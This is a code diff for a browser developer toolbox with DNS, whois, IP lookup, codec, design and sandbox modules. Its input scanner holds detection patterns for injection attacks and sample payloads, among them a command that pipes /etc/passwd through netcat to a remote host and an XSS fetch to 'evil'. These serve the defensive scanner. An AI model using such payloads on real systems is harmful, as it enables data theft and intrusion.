+    var t = document.createElement('table');
+    t.className = 'kv';
+    pairs.forEach(function (p) {
+      var tr = document.createElement('tr');
+      var a = document.createElement('td');
+      a.textContent = p[0];
+      var b = document.createElement('td');
+      b.textContent = p[1] === undefined || p[1] === null || p[1] === '' ? '\u2014' : String(p[1]);
+      tr.appendChild(a); tr.appendChild(b);
+      t.appendChild(tr);
+    });
+    return t;
+  }
+
+  function renderTable(node, pairs) {
+    clearNode(node);
+    node.appendChild(kvTable(pairs));
+  }
+
+  /* =========================================================
+     navigation
+     ========================================================= */
+  var MODS = ['m-vuln', 'm-net', 'm-osint', 'm-dev', 'm-design', 'm-storage', 'm-sandbox'];
+
+  function showMod(id) {
+    if (MODS.indexOf(id) === -1) return;
+    $$('.module').forEach(function (m) { m.classList.toggle('active', m.id === id); });
+    $$('.nav-item').forEach(function (n) { n.classList.toggle('active', n.dataset.mod === id); });
+    if (location.hash.slice(1) !== id) history.replaceState(null, '', '#' + id);
+  }
+
+  $('#nav').addEventListener('click', function (e) {
+    var btn = e.target.closest('.nav-item');
+    if (btn) showMod(btn.dataset.mod);
+  });
+
+  document.addEventListener('keydown', function (e) {
+    if (e.target.matches('input, textarea, select')) return;
+    if (e.altKey && /^[1-7]$/.test(e.key)) {
+      e.preventDefault();
+      showMod(MODS[Number(e.key) - 1]);
+    }
+  });
+
+  /* =========================================================
+     1. VULN SCANNER  (local signature lint)
+     ========================================================= */
+  var RULES = [
+    { re: /\b(union\s+select|select\s+.*\s+from|insert\s+into|drop\s+table|delete\s+from|update\s+\w+\s+set)\b/i, sev: 'bad',  msg: 'SQL keyword sequence' },
+    { re: /('|%27)\s*(or|and)\s+('|%27)?\d+\s*=\s*('|%27)?\d+/i,                                   sev: 'bad',  msg: 'SQL tautology (OR 1=1)' },
+    { re: /(--|#|\/\*)[\s\S]*$/m,                                                                   sev: 'warn', msg: 'SQL comment terminator' },
+    { re: /<\s*script[\s>]/i,                                                                       sev: 'bad',  msg: 'XSS: script tag' },
+    { re: /\bon[a-z]+\s*=/i,                                                                        sev: 'bad',  msg: 'XSS: inline event handler' },
+    { re: /javascript\s*:/i,                                                                        sev: 'bad',  msg: 'XSS: javascript: URI' },
+    { re: /<\s*(iframe|object|embed|svg|img)[\s>]/i,                                                sev: 'warn', msg: 'XSS: risky HTML element' },
+    { re: /(document\.(cookie|domain)|window\.(location|open)|eval\s*\()/i,                         sev: 'warn', msg: 'DOM sink reference' },
+    { re: /(\.\.\/|\.\.\\|%2e%2e%2f|%2e%2e\/)/i,                                                    sev: 'warn', msg: 'Path traversal sequence' },
+    { re: /(\$\{|\{\{|\{%|<%)/ ,                                                                     sev: 'warn', msg: 'Template injection marker' },
+    { re: /(;\s*(cat|ls|whoami|id|curl|wget)\b|\|\s*(cat|ls|whoami|id)\b|`[^`]*`)/i,                sev: 'bad',  msg: 'Command injection pattern' },
+    { re: /(169\.254\.169\.254|metadata\.google\.internal|\[::1\]|127\.0\.0\.1)/i,                   sev: 'warn', msg: 'SSRF target address' }
+  ];
+
+  var SAMPLES = [
+    "' OR 1=1 -- ",
+    "<script>alert(document.cookie)</script>",
+    "<img src=x onerror=fetch('//evil')>",
+    "../../../../etc/passwd",
+    "{{7*7}}",
+    "; cat /etc/passwd | nc 10.0.0.1 4444",
+    "http://169.254.169.254/latest/meta-data/"
+  ];
+
+  function scanPayload() {
+    var input = $('#vuln-in').value;
+    var out = $('#vuln-out');
+    clearNode(out);
+
+    if (!input.trim()) {
+      log(out, '// nothing to scan', 'dim');
+      return;
+    }
+
+    var hits = RULES.filter(function (r) { return r.re.test(input); });
+
+    log(out, 'INPUT LENGTH: ' + input.length + ' chars', 'dim');
+    log(out, 'RULES EVALUATED: ' + RULES.length, 'dim');
+    log(out, '\u2500'.repeat(38), 'dim');
+
+    if (!hits.length) {
+      log(out, '[PASS] no known signature matched', 'ok');
+      log(out, 'note: absence of a signature is not proof of safety.', 'dim');
+      return;
+    }
+
+    hits.forEach(function (h) {
+      log(out, '[' + (h.sev === 'bad' ? 'CRITICAL' : 'WARN') + '] ' + h.msg, h.sev);
+    });
+    log(out, '\u2500'.repeat(38), 'dim');
+    log(out, hits.length + ' finding(s) \u2014 treat this input as untrusted.', 'warn');
+  }
+
+  /* =========================================================
+     2. DNS over HTTPS (Cloudflare)
+     ========================================================= */
+  var DOH = 'https://cloudflare-dns.com/dns-query';
+
+  function doh(name, type) {
+    var url = DOH + '?name=' + encodeURIComponent(name) + '&type=' + encodeURIComponent(type);
+    return fetch(url, { headers: { accept: 'application/dns-json' } }).then(function (r) {
+      if (!r.ok) throw new Error('DNS query failed (HTTP ' + r.status + ')');
+      return r.json();
+    });
+  }
+
+  function cleanHost(v) {
+    return String(v || '').trim()
+      .replace(/^https?:\/\//i, '')
+      .replace(/\/.*$/, '')
+      .replace(/:\d+$/, '')
+      .toLowerCase();
+  }
+
+  var HOST_RE = /^(?=.{1,253}$)([a-z0-9](?:[a-z0-9-]{0,61}[a-z0-9])?\.)+[a-z]{2,}$/;
+
+  function resolveDns() {
+    var host = cleanHost($('#dns-in').value);
+    var type = $('#dns-type').value;
+    var out = $('#dns-out');
+    clearNode(out);
+
+    if (!HOST_RE.test(host)) { log(out, 'invalid hostname', 'bad'); return; }
+
+    log(out, '> ' + type + ' ' + host, 'cy');
+    doh(host, type).then(function (j) {
+      var answers = j.Answer || [];
+      if (!answers.length) { log(out, '(no records)', 'dim'); return; }
+      answers.forEach(function (a) {
+        log(out, a.data + '   [TTL ' + a.TTL + ']', 'ok');
+      });
+    }).catch(function (e) { log(out, errMsg(e), 'bad'); });
+  }
+
+  /* =========================================================
+     3. Domain posture
+     ========================================================= */
+  function posture() {
+    var host = cleanHost($('#posture-in').value);
+    var out = $('#posture-out');
+    clearNode(out);
+
+    if (!HOST_RE.test(host)) { log(out, 'invalid hostname', 'bad'); return; }
+    log(out, '> auditing ' + host, 'cy');
+
+    Promise.all([
+      doh(host, 'A').catch(function () { return {}; }),
+      doh(host, 'MX').catch(function () { return {}; }),
+      doh(host, 'TXT').catch(function () { return {}; }),
+      doh(host, 'CAA').catch(function () { return {}; }),
+      doh(host, 'NS').catch(function () { return {}; })
+    ]).then(function (res) {
+      var a = (res[0].Answer || []).filter(function (x) { return x.type === 1; }).map(function (x) { return x.data; });
+      var mx = (res[1].Answer || []).map(function (x) { return x.data; });
+      var txt = (res[2].Answer || []).map(function (x) { return x.data.replace(/^"|"$/g, ''); });
+      var caa = (res[3].Answer || []).map(function (x) { return x.data; });
+      var ns = (res[4].Answer || []).map(function (x) { return x.data; });
+
+      var spf = txt.filter(function (t) { return /^v=spf1/i.test(t); });
+      var dmarcTxt = txt.filter(function (t) { return /^v=DMARC1/i.test(t); });
+      var dkim = txt.filter(function (t) { return /v=DKIM1/i.test(t); });
+
+      log(out, '\u2500\u2500 records \u2500\u2500', 'dim');
+      log(out, 'A     : ' + (a.join(', ') || 'none'), a.length ? 'ok' : 'warn');
+      log(out, 'NS    : ' + (ns.join(', ') || 'none'), ns.length ? 'ok' : 'warn');
+      log(out, 'MX    : ' + (mx.join(', ') || 'none'), mx.length ? 'ok' : 'dim');
+
+      log(out, '\u2500\u2500 email auth \u2500\u2500', 'dim');
+      log(out, 'SPF   : ' + (spf.length ? 'present' : 'MISSING'), spf.length ? 'ok' : 'warn');
+      log(out, 'DMARC : ' + (dmarcTxt.length ? 'present' : 'MISSING'), dmarcTxt.length ? 'ok' : 'warn');
+      log(out, 'DKIM  : ' + (dkim.length ? 'present' : 'not found on apex'), dkim.length ? 'ok' : 'dim');
+
+      log(out, '\u2500\u2500 TLS policy \u2500\u2500', 'dim');
+      log(out, 'CAA   : ' + (caa.join(' | ') || 'not set (any CA may issue)'), caa.length ? 'ok' : 'warn');
+
+      if (dmarcTxt.length) log(out, 'DMARC policy: ' + dmarcTxt[0], 'dim');
+    }).catch(function (e) { log(out, errMsg(e), 'bad'); });
+  }
+
+  /* =========================================================
+     4. WebSocket monitor
+     ========================================================= */
+  var ws = null;
+
+  function wsToggle() {
+    var out = $('#ws-out');
+    var btn = $('[data-act="ws"]');
+
+    if (ws) {
+      try { ws.close(); } catch (e) { /* ignore */ }
+      ws = null;
+      btn.textContent = 'Link';
+      log(out, '-- closed by user --', 'dim');
+      return;
+    }
+
+    var url = $('#ws-in').value.trim();
+    if (!/^wss?:\/\/[^\s]+$/i.test(url)) { log(out, 'invalid ws:// or wss:// URL', 'bad'); return; }
+
+    log(out, '> connecting ' + url, 'cy');
+    try {
+      ws = new WebSocket(url);
+    } catch (e) {
+      log(out, 'connect error: ' + errMsg(e), 'bad');
+      ws = null;
+      return;
+    }
+
+    btn.textContent = 'Unlink';
+    ws.onopen = function () { log(out, '[open] handshake complete', 'ok'); };
+    ws.onmessage = function (ev) {
+      var data = typeof ev.data === 'string' ? ev.data : '[binary ' + (ev.data.size || ev.data.byteLength || 0) + ' bytes]';
+      log(out, '[recv] ' + data.slice(0, 2000), 'cy');
+    };
+    ws.onerror = function () { log(out, '[error] transport failure', 'bad'); };
+    ws.onclose = function (ev) {
+      log(out, '[close] code=' + ev.code + ' clean=' + ev.wasClean, 'warn');
+      ws = null;
+      btn.textContent = 'Link';
+    };
+  }
+
+  function wsSend() {
+    var msg = $('#ws-msg').value;
+    if (!ws || ws.readyState !== WebSocket.OPEN) { log($('#ws-out'), 'socket not open', 'bad'); return; }
+    ws.send(msg);
+    log($('#ws-out'), '[sent] ' + msg, 'ok');
+    $('#ws-msg').value = '';
+  }
+
+  /* =========================================================
+     5. IP intelligence
+     ========================================================= */
+  var IPV4 = /^(\d{1,3}\.){3}\d{1,3}$/;
+  var IPV6 = /^[0-9a-f:]+$/i;
+
+  function traceIp() {
+    var ip = $('#ip-in').value.trim();
+    var out = $('#ip-out');
+    clearNode(out);
+
+    if (!IPV4.test(ip) && !(ip.indexOf(':') !== -1 && IPV6.test(ip))) {
+      log(out, 'invalid IP address', 'bad');
+      return;
+    }
+
+    log(out, '> tracing ' + ip, 'cy');
+    fetch('https://ipwho.is/' + encodeURIComponent(ip))
+      .then(function (r) { return r.json(); })
+      .then(function (j) {
+        if (j.success === false) { log(out, 'lookup failed: ' + (j.message || 'unknown'), 'bad'); return; }
+        renderTable(out, [
+          ['IP', j.ip],
+          ['Type', j.type],
+          ['Continent', j.continent],
+          ['Country', j.country + ' (' + j.country_code + ')'],
+          ['Region', j.region],
+          ['City', j.city],
+          ['Postal', j.postal],
+          ['Latitude', j.latitude],
+          ['Longitude', j.longitude],
+          ['Timezone', j.timezone && j.timezone.id],
+          ['ISP', j.connection && j.connection.isp],
+          ['Org', j.connection && j.connection.org],
+          ['ASN', j.connection && j.connection.asn]
+        ]);
+      })
+      .catch(function (e) { log(out, errMsg(e), 'bad'); });
+  }
+
+  /* =========================================================
+     6. RDAP whois
+     ========================================================= */
+  function whois() {
+    var d = cleanHost($('#who-in').value);
+    var out = $('#who-out');
+    clearNode(out);
+
+    if (!HOST_RE.test(d)) { log(out, 'invalid domain', 'bad'); return; }
+    log(out, '> rdap ' + d, 'cy');
+
+    fetch('https://rdap.org/domain/' + encodeURIComponent(d))
+      .then(function (r) {
+        if (!r.ok) throw new Error('RDAP returned HTTP ' + r.status);
+        return r.json();
+      })
+      .then(function (j) {
+        var events = {};
+        (j.events || []).forEach(function (e) { events[e.eventAction] = e.eventDate; });
+        var registrar = '';
+        (j.entities || []).forEach(function (ent) {
+          if ((ent.roles || []).indexOf('registrar') !== -1) {
+            (ent.vcardArray && ent.vcardArray[1] || []).forEach(function (f) {
+              if (f[0] === 'fn') registrar = f[3];
             });
-        }
-        function genFavicon() {
-            const c = document.getElementById('fav-can'), ctx = c.getContext('2d'), e = document.getElementById('fav-e').value;
-            ctx.fillStyle = document.getElementById('fav-bg').value; ctx.fillRect(0,0,64,64); ctx.font = "40px serif"; ctx.fillText(e,12,45);
-            document.getElementById('fav-pre').src = c.toDataURL();
-        }
-        function setLS() { localStorage.setItem(document.getElementById('ls-k').value, document.getElementById('ls-v').value); refreshLS(); }
-        function refreshLS() {
-            const o = document.getElementById('ls-out'); o.innerHTML = '';
-            for(let i=0; i<localStorage.length; i++) o.innerHTML += `<div>${localStorage.key(i)}: ${localStorage.getItem(localStorage.key(i))}</div>`;
-        }
-        function compile() {
-            const p = document.getElementById('code-pre').contentWindow.document; p.open(); p.write(document.getElementById('code-in').value); p.close();
-        }
+          }
+        });
+        var ns = (j.nameservers || []).map(function (n) { return n.ldhName; }).join(', ');
 
-        // Init
-        genPalette(); genFavicon(); refreshLS();
-    </script>
+        renderTable(out, [
+          ['Domain', j.ldhName],
+          ['Status', (j.status || []).join(', ')],
+          ['Registrar', registrar],
+          ['Registered', events.registration],
+          ['Updated', events['last changed']],
+          ['Expires', events.expiration],
+          ['Nameservers', ns],
+          ['DNSSEC', j.secureDNS && j.secureDNS.delegationSigned ? 'signed' : 'unsigned']
+        ]);
+      })
+      .catch(function (e) { log(out, errMsg(e), 'bad'); });
+  }
+
+  /* =========================================================
+     7. Minifier
+     ========================================================= */
+  function minify(src) {
+    var out = '', i = 0, n = src.length, prev = '';
+
+    while (i < n) {
+      var c = src[i], d = src[i + 1];
+
+      if (c === '"' || c === "'" || c === '`') {
+        var q = c, j = i + 1;
+        while (j < n) {
+          if (src[j] === '\\') { j += 2; continue; }
+          if (src[j] === q) { j++; break; }
+          j++;
+        }
+        out += src.slice(i, j); prev = q; i = j; continue;
+      }
+
+      if (c === '/' && d === '/') { while (i < n && src[i] !== '\n') i++; continue; }
+      if (c === '/' && d === '*') {
+        i += 2;
+        while (i < n && !(src[i] === '*' && src[i + 1] === '/')) i++;
+        i += 2; continue;
+      }
+
+      if (c === '/' && (prev === '' || /[=(,:;[!&|?{};+\-*%^~<>]/.test(prev))) {
+        var k = i + 1, inClass = false;
+        while (k < n) {
+          var ch = src[k];
+          if (ch === '\\') { k += 2; continue; }
+          if (ch === '[') inClass = true;
+          else if (ch === ']') inClass = false;
+          else if (ch === '/' && !inClass) { k++; break; }
+          else if (ch === '\n') break;
+          k++;
+        }
+        out += src.slice(i, k); prev = '/'; i = k; continue;
+      }
+
+      if (/\s/.test(c)) {
+        var m = i;
+        while (m < n && /\s/.test(src[m])) m++;
+        var nextCh = src[m] || '';
+        if (/[\w$]/.test(prev) && /[\w$]/.test(nextCh)) out += ' ';
+        i = m; continue;
+      }
+
+      out += c; prev = c; i++;
+    }
+    return out;
+  }
+
+  function runMinify() {
+    var src = $('#min-in').value;
+    var before = src.length;
+    var after = minify(src);
+    $('#min-in').value = after;
+    var pct = before ? Math.round((1 - after.length / before) * 100) : 0;
+    setText($('#min-stat'), before + ' \u2192 ' + after.length + ' bytes (' + pct + '% smaller)');
+    toast('compressed ' + pct + '%');
+  }
+
+  /* =========================================================
+     8. Renamer
+     ========================================================= */
+  function rename() {
+    var pre = $('#ren-pre').value;
+    var ext = $('#ren-ext').value.replace(/^\./, '');
+    var start = Math.max(0, parseInt($('#ren-start').value, 10) || 0);
+    var count = Math.min(500, Math.max(1, parseInt($('#ren-num').value, 10) || 1));
+    var pad = Math.min(8, Math.max(1, parseInt($('#ren-pad').value, 10) || 1));
+
+    var lines = [];
+    for (var i = 0; i < count; i++) {
+      var num = String(start + i);
+      while (num.length < pad) num = '0' + num;
+      lines.push(pre + num + (ext ? '.' + ext : ''));
+    }
+    $('#ren-out').value = lines.join('\n');
+  }
+
+  /* =========================================================
+     9. Markdown (safe renderer)
+     ========================================================= */
+  function escapeHtml(s) {
+    return s.replace(/&/g, '&amp;').replace(/</g, '&lt;').replace(/>/g, '&gt;')
+            .replace(/"/g, '&quot;').replace(/'/g, '&#39;');
+  }
+
+  function mdToHtml(src) {
+    var blocks = [], inline = [];
+    var s = escapeHtml(src);
+
+    s = s.replace(/```([\s\S]*?)```/g, function (m, code) {
+      blocks.push(code.replace(/^\n/, ''));
+      return '\u0000B' + (blocks.length - 1) + '\u0000';
+    });
+
+    s = s.replace(/`([^`\n]+)`/g, function (m, code) {
+      inline.push(code);
+      return '\u0000I' + (inline.length - 1) + '\u0000';
+    });
+
+    s = s.replace(/^######\s+(.*)$/gm, '<h6>$1</h6>')
+         .replace(/^#####\s+(.*)$/gm, '<h5>$1</h5>')
+         .replace(/^####\s+(.*)$/gm, '<h4>$1</h4>')
+         .replace(/^###\s+(.*)$/gm, '<h3>$1</h3>')
+         .replace(/^##\s+(.*)$/gm, '<h2>$1</h2>')
+         .replace(/^#\s+(.*)$/gm, '<h1>$1</h1>');
+
+    s = s.replace(/\*\*([^*\n]+)\*\*/g, '<strong>$1</strong>')
+         .replace(/(^|[^*])\*([^*\n]+)\*(?!\*)/g, '$1<em>$2</em>')
+         .replace(/~~([^~\n]+)~~/g, '<del>$1</del>');
+
+    s = s.replace(/\[([^\]\n]+)\]\((https?:\/\/[^\s)]+)\)/g,
+      '<a href="$2" target="_blank" rel="noopener noreferrer nofollow">$1</a>');
+
+    s = s.replace(/^---+$/gm, '<hr>');
+
+    s = s.replace(/(?:^|\n)((?:[-*]\s+.+(?:\n|$))+)/g, function (m, block) {
+      var items = block.trim().split('\n').map(function (l) {
+        return '<li>' + l.replace(/^[-*]\s+/, '') + '</li>';
+      }).join('');
+      return '\n<ul>' + items + '</ul>\n';
+    });
+
+    s = s.split(/\n{2,}/).map(function (chunk) {
+      var t = chunk.trim();
+      if (!t) return '';
+      if (/^<(h[1-6]|pre|ul|ol|hr|blockquote)/.test(t)) return t;
+      return '<p>' + t.replace(/\n/g, '<br>') + '</p>';
+    }).join('\n');
+
+    s = s.replace(/\u0000I(\d+)\u0000/g, function (m, i) { return '<code>' + inline[Number(i)] + '</code>'; });
+    s = s.replace(/\u0000B(\d+)\u0000/g, function (m, i) { return '<pre><code>' + blocks[Number(i)] + '</code></pre>'; });
+
+    return s;
+  }
+
+  function renderMD() {
+    var html = mdToHtml($('#md-in').value);
+    /* html is built only from escaped text plus a fixed tag whitelist */
+    $('#md-out').innerHTML = html;
+  }
+
+  /* =========================================================
+     10. Codecs / hashes
+     ========================================================= */
+  function b64encode(str) {
+    var bytes = new TextEncoder().encode(str);
+    var bin = '';
+    for (var i = 0; i < bytes.length; i++) bin += String.fromCharCode(bytes[i]);
+    return btoa(bin);
+  }
+
+  function b64decode(b64) {
+    var bin = atob(b64.replace(/\s+/g, ''));
+    var bytes = new Uint8Array(bin.length);
+    for (var i = 0; i < bin.length; i++) bytes[i] = bin.charCodeAt(i);
+    return new TextDecoder().decode(bytes);
+  }
+
+  function codecOut(text, cls) {
+    var out = $('#codec-out');
+    clearNode(out);
+    log(out, text, cls || 'ok');
+  }
+
+  function sha256() {
+    var v = $('#hash-in').value;
+    var out = $('#hash-out');
+    clearNode(out);
+    if (!v) { log(out, 'nothing to hash', 'dim'); return; }
+    crypto.subtle.digest('SHA-256', new TextEncoder().encode(v)).then(function (buf) {
+      var hex = Array.prototype.map.call(new Uint8Array(buf), function (b) {
+        return b.toString(16).padStart(2, '0');
+      }).join('');
+      log(out, hex, 'ok');
+    }).catch(function (e) { log(out, errMsg(e), 'bad'); });
+  }
+
+  function decodeJwt() {
+    var raw = $('#jwt-in').value.trim();
+    var out = $('#jwt-out');
+    clearNode(out);
+    var parts = raw.split('.');
+    if (parts.length < 2) { log(out, 'not a JWT (expected 3 dot-separated parts)', 'bad'); return; }
+
+    function b64url(s) {
+      s = s.replace(/-/g, '+').replace(/_/g, '/');
+      while (s.length % 4) s += '=';
+      return b64decode(s);
+    }
+
+    try {
+      log(out, 'HEADER', 'dim');
+      log(out, JSON.stringify(JSON.parse(b64url(parts[0])), null, 2), 'cy');
+      log(out, 'PAYLOAD', 'dim');
+      log(out, JSON.stringify(JSON.parse(b64url(parts[1])), null, 2), 'ok');
+      log(out, 'signature NOT verified \u2014 decode only', 'warn');
+    } catch (e) {
+      log(out, 'decode failed: ' + errMsg(e), 'bad');
+    }
+  }
+
+  function genUuid() {
+    var n = Math.min(100, Math.max(1, parseInt($('#uuid-num').value, 10) || 1));
+    var out = $('#uuid-out');
+    clearNode(out);
+    for (var i = 0; i < n; i++) log(out, crypto.randomUUID(), 'ok');
+  }
+
+  function genSecret() {
+    var len = Math.min(128, Math.max(8, parseInt($('#sec-len').value, 10) || 32));
+    var alphabet = 'ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz0123456789!@#$%^&*-_=+';
+    var bytes = new Uint8Array(len);
+    crypto.getRandomValues(bytes);
+    var s = '';
+    for (var i = 0; i < len; i++) s += alphabet[bytes[i] % alphabet.length];
+    var out = $('#sec-out');
+    clearNode(out);
+    log(out, s, 'ok');
+  }
+
+  /* =========================================================
+     11. Design engine
+     ========================================================= */
+  function pxToRem() {
+    var px = parseFloat($('#unit-px').value);
+    var base = parseFloat($('#unit-base').value) || 16;
+    var out = $('#unit-rem');
+    if (isNaN(px)) { setText(out, '0.000rem'); return; }
+    setText(out, (px / base).toFixed(3) + 'rem');
+  }
+
+  function remToPx() {
+    var rem = parseFloat($('#unit-rem-in').value);
+    var base = parseFloat($('#unit-base').value) || 16;
+    var out = $('#unit-px-out');
+    if (isNaN(rem)) { setText(out, ''); return; }
+    setText(out, rem + 'rem = ' + (rem * base).toFixed(2) + 'px');
+  }
+
+  function hexToRgb(hex) {
+    var m = /^#?([a-f\d]{2})([a-f\d]{2})([a-f\d]{2})$/i.exec(hex);
+    if (!m) return null;
+    return { r: parseInt(m[1], 16), g: parseInt(m[2], 16), b: parseInt(m[3], 16) };
+  }
+
+  function rgbToHsl(r, g, b) {
+    r /= 255; g /= 255; b /= 255;
+    var max = Math.max(r, g, b), min = Math.min(r, g, b);
+    var h = 0, s = 0, l = (max + min) / 2;
+    var d = max - min;
+    if (d) {
+      s = l > 0.5 ? d / (2 - max - min) : d / (max + min);
+      if (max === r) h = ((g - b) / d + (g < b ? 6 : 0));
+      else if (max === g) h = (b - r) / d + 2;
+      else h = (r - g) / d + 4;
+      h *= 60;
+    }
+    return { h: h, s: s * 100, l: l * 100 };
+  }
+
+  function hslToHex(h, s, l) {
+    s /= 100; l /= 100;
+    var c = (1 - Math.abs(2 * l - 1)) * s;
+    var x = c * (1 - Math.abs(((h / 60) % 2) - 1));
+    var m = l - c / 2;
+    var r = 0, g = 0, b = 0;
+    if (h < 60) { r = c; g = x; }
+    else if (h < 120) { r = x; g = c; }
+    else if (h < 180) { g = c; b = x; }
+    else if (h < 240) { g = x; b = c; }
+    else if (h < 300) { r = x; b = c; }
+    else { r = c; b = x; }
+    function toHex(v) {
+      var n = Math.round((v + m) * 255);
+      return Math.max(0, Math.min(255, n)).toString(16).padStart(2, '0');
+    }
+    return '#' + toHex(r) + toHex(g) + toHex(b);
+  }
+
+  function luminance(hex) {
+    var c = hexToRgb(hex);
+    if (!c) return 0;
+    var ch = [c.r, c.g, c.b].map(function (v) {
+      v /= 255;
+      return v <= 0.03928 ? v / 12.92 : Math.pow((v + 0.055) / 1.055, 2.4);
+    });
+    return 0.2126 * ch[0] + 0.7152 * ch[1] + 0.0722 * ch[2];
+  }
+
+  function contrast(a, b) {
+    var la = luminance(a), lb = luminance(b);
+    var hi = Math.max(la, lb), lo = Math.min(la, lb);
+    return (hi + 0.05) / (lo + 0.05);
+  }
+
+  function genPalette() {
+    var hex = $('#clr-hex').value.trim();
+    if (!/^#?[0-9a-f]{6}$/i.test(hex)) return;
+    if (hex[0] !== '#') hex = '#' + hex;
+    $('#clr-seed').value = hex;
+
+    var rgb = hexToRgb(hex);
+    var hsl = rgbToHsl(rgb.r, rgb.g, rgb.b);
+    var steps = [92, 76, 60, 44, 28];
+    var host = $('#pal-out');
+    clearNode(host);
+    var tokens = [];
+
+    steps.forEach(function (l, idx) {
+      var c = hslToHex(hsl.h, hsl.s, l);
+      var cell = document.createElement('div');
+      cell.style.background = c;
+      cell.textContent = c;
+      cell.style.color = luminance(c) > 0.4 ? '#000' : '#fff';
+      cell.title = 'click to copy ' + c;
+      cell.addEventListener('click', function () {
+        copyText(c).then(function () { toast('copied ' + c); });
+      });
+      host.appendChild(cell);
+      tokens.push('--c-' + (idx + 1) + ': ' + c + ';');
+    });
+
+    var onBlack = contrast(hex, '#000000');
+    var onWhite = contrast(hex, '#ffffff');
+    setText($('#pal-meta'),
+      'base ' + hex + '  |  hsl(' + Math.round(hsl.h) + ' ' + Math.round(hsl.s) + '% ' + Math.round(hsl.l) + '%)' +
+      '  |  contrast vs #000 ' + onBlack.toFixed(2) + ':1' +
+      '  |  vs #fff ' + onWhite.toFixed(2) + ':1' +
+      '  |  AA-large ' + (Math.max(onBlack, onWhite) >= 3 ? 'PASS' : 'FAIL') +
+      '  |  AA-body ' + (Math.max(onBlack, onWhite) >= 4.5 ? 'PASS' : 'FAIL') +
+      '\n' + tokens.join(' '));
+  }
+
+  /* =========================================================
+     12. localStorage auditor
+     ========================================================= */
+  function lsRender() {
+    var out = $('#ls-out');
+    clearNode(out);
+    var keys = [];
+    for (var i = 0; i < localStorage.length; i++) keys.push(localStorage.key(i));
+    keys.sort();
+
+    if (!keys.length) { log(out, '// empty', 'dim'); return; }
+
+    keys.forEach(function (k) {
+      var row = document.createElement('div');
+      row.style.display = 'flex';
+      row.style.gap = '8px';
+      row.style.alignItems = 'baseline';
+      row.style.borderBottom = '1px solid #0b1220';
+      row.style.padding = '3px 0';
+
+      var name = document.createElement('span');
+      name.style.color = '#00f2ff';
+      name.textContent = k;
+
+      var val = document.createElement('span');
+      val.style.flex = '1';
+      val.style.color = '#94a3b8';
+      val.style.overflow = 'hidden';
+      val.style.textOverflow = 'ellipsis';
+      val.style.whiteSpace = 'nowrap';
+      val.textContent = localStorage.getItem(k);
+
+      var del = document.createElement('button');
+      del.className = 'btn sm danger';
+      del.textContent = 'x';
+      del.addEventListener('click', function () {
+        localStorage.removeItem(k);
+        lsRender();
+      });
+
+      row.appendChild(name); row.appendChild(val); row.appendChild(del);
+      out.appendChild(row);
+    });
+  }
+
+  function lsSet() {
+    var k = $('#ls-k').value.trim();
+    if (!k) { toast('key required', true); return; }
+    localStorage.setItem(k, $('#ls-v').value);
+    $('#ls-k').value = '';
+    $('#ls-v').value = '';
+    lsRender();
+  }
+
+  function lsExport() {
+    var obj = {};
+    for (var i = 0; i < localStorage.length; i++) {
+      var k = localStorage.key(i);
+      obj[k] = localStorage.getItem(k);
+    }
+    var blob = new Blob([JSON.stringify(obj, null, 2)], { type: 'application/json' });
+    var a = document.createElement('a');
+    a.href = URL.createObjectURL(blob);
+    a.download = 'omni-deck-storage.json';
+    a.click();
+    setTimeout(function () { URL.revokeObjectURL(a.href); }, 2000);
+    toast('exported');
+  }
+
+  function lsImport() {
+    var input = document.createElement('input');
+    input.type = 'file';
+    input.accept = 'application/json,.json';
+    input.addEventListener('change', function () {
+      var f = input.files && input.files[0];
+      if (!f) return;
+      var reader = new FileReader();
+      reader.onload = function () {
+        try {
+          var obj = JSON.parse(String(reader.result));
+          if (!obj || typeof obj !== 'object' || Array.isArray(obj)) throw new Error('expected a JSON object');
+          Object.keys(obj).forEach(function (k) {
+            localStorage.setItem(k, String(obj[k]));
+          });
+          lsRender();
+          toast('imported ' + Object.keys(obj).length + ' keys');
+        } catch (e) { toast('import failed: ' + errMsg(e), true); }
+      };
+      reader.readAsText(f);
+    });
+    input.click();
+  }
+
+  /* =========================================================
+     13. Favicon forge
+     ========================================================= */
+  function genFavicon() {
+    var canvas = document.createElement('canvas');
+    canvas.width = 64; canvas.height = 64;
+    var ctx = canvas.getContext('2d');
+
+    ctx.fillStyle = $('#fav-bg').value;
+    ctx.fillRect(0, 0, 64, 64);
+
+    ctx.fillStyle = $('#fav-fg').value;
+    ctx.font = '40px "Segoe UI Emoji","Apple Color Emoji","Noto Color Emoji",sans-serif';
+    ctx.textAlign = 'center';
+    ctx.textBaseline = 'middle';
+    ctx.fillText($('#fav-e').value || '\u26A1', 32, 34);
+
+    var url = canvas.toDataURL('image/png');
+    $('#fav-pre').src = url;
+    setText($('#fav-out'), '<link rel="icon" type="image/png" href="' + url.slice(0, 64) + '...">');
+    $('#fav-pre').dataset.png = url;
+  }
+
+  /* =========================================================
+     14. Sandbox
+     ========================================================= */
+  var TEMPLATES = {
+    blank: '<!DOCTYPE html><html><head><meta charset="utf-8"><style>body{font-family:system-ui;padding:24px;background:#0b1220;color:#e2e8f0}</style></head><body><h1>Sandbox ready</h1><p>Scripts run here, isolated from the parent page.</p></body></html>',
+    canvas: '<!DOCTYPE html><html><head><meta charset="utf-8"><style>html,body{margin:0;height:100%;background:#020617;overflow:hidden}</style></head><body><canvas id="c"></canvas><script>var c=document.getElementById("c"),x=c.getContext("2d");function r(){c.width=innerWidth;c.height=innerHeight}r();addEventListener("resize",r);var t=0;(function f(){x.fillStyle="rgba(2,6,23,.12)";x.fillRect(0,0,c.width,c.height);for(var i=0;i<40;i++){var a=t/40+i;x.beginPath();x.arc(c.width/2+Math.cos(a)*i*7,c.height/2+Math.sin(a*1.3)*i*7,2.4,0,7);x.fillStyle="hsl("+(i*9+t*2)%360+",100%,60%)";x.fill()}t+=.6;requestAnimationFrame(f)})();<\/script></body></html>',
+    fetch: '<!DOCTYPE html><html><head><meta charset="utf-8"><style>body{font-family:monospace;padding:24px;background:#0b1220;color:#e2e8f0}</style></head><body><h3>fetch() demo</h3><pre id="o">running...</pre><script>fetch("https://example.com").then(function(r){document.getElementById("o").textContent="status "+r.status}).catch(function(e){document.getElementById("o").textContent="blocked: "+e.message});<\/script></body></html>'
+  };
+
+  var sbUrl = null;
+
+  function sbRun() {
+    var code = $('#code-in').value;
+    var frame = $('#sb-frame');
+    if (!code.trim()) { toast('no code to run', true); return; }
+
+    if (sbUrl) { URL.revokeObjectURL(sbUrl); sbUrl = null; }
